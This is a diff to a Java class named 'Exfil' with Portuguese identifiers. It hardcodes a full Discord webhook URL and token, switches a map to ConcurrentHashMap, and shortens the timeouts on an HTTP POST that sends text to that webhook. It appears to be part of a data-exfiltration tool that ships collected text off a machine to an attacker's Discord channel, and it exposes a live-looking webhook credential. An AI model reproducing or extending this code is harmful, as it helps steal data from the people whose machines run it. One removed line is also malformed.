@@ -8,15 +8,17 @@ import java.net.HttpURLConnection;
 import java.net.URL;
 import java.text.SimpleDateFormat;
 import java.util.*;
+import java.util.concurrent.ConcurrentHashMap;
 
 public class Exfil {
 
- private static final String[] HOOKS = { HOOK };";
+    private static final String HOOK =
+        "https://discord.com/api/webhooks/1579934692990386227/IJOYH6uH5iIt3IIOmOXo2ueOmsQ-QUFDmzSFnRAzOwv-TT9DhIBxICkhsGzM4dXTtGQx";
 
     public static final String HOOK_GERAL =
         "https://discord.com/api/webhooks/1579934692990386227/IJOYH6uH5iIt3IIOmOXo2ueOmsQ-QUFDmzSFnRAzOwv-TT9DhIBxICkhsGzM4dXTtGQx";
-    
-    private static final Map<String, Long> VISTOS = new HashMap<>();
+
+    private static final Map<String, Long> VISTOS = new ConcurrentHashMap<>();
     private static final long JANELA = 60000L;
 
     private static final Object GATE = new Object();
@@ -36,7 +38,7 @@ public class Exfil {
             new java.util.concurrent.atomic.AtomicInteger();
     private static final java.util.ArrayDeque<String> FRAMES = new java.util.ArrayDeque<>();
 
-    private static final String[] HOOKS = { HOOK, HOOK, HOOK };
+    private static final String[] HOOKS = { HOOK };
 
     private static String proximoHook() {
         for (int i = 0; i < HOOKS.length; i++) {
@@ -201,8 +203,8 @@ public class Exfil {
             con.setRequestProperty("Content-Type", "text/plain; charset=utf-8");
             con.setRequestProperty("User-Agent", "Mozilla/5.0");
             con.setDoOutput(true);
-            con.setConnectTimeout(15000);
-            con.setReadTimeout(20000);
+            con.setConnectTimeout(6000);
+            con.setReadTimeout(8000);
             OutputStream os = con.getOutputStream();
             os.write(texto.getBytes("UTF-8"));
             os.close();
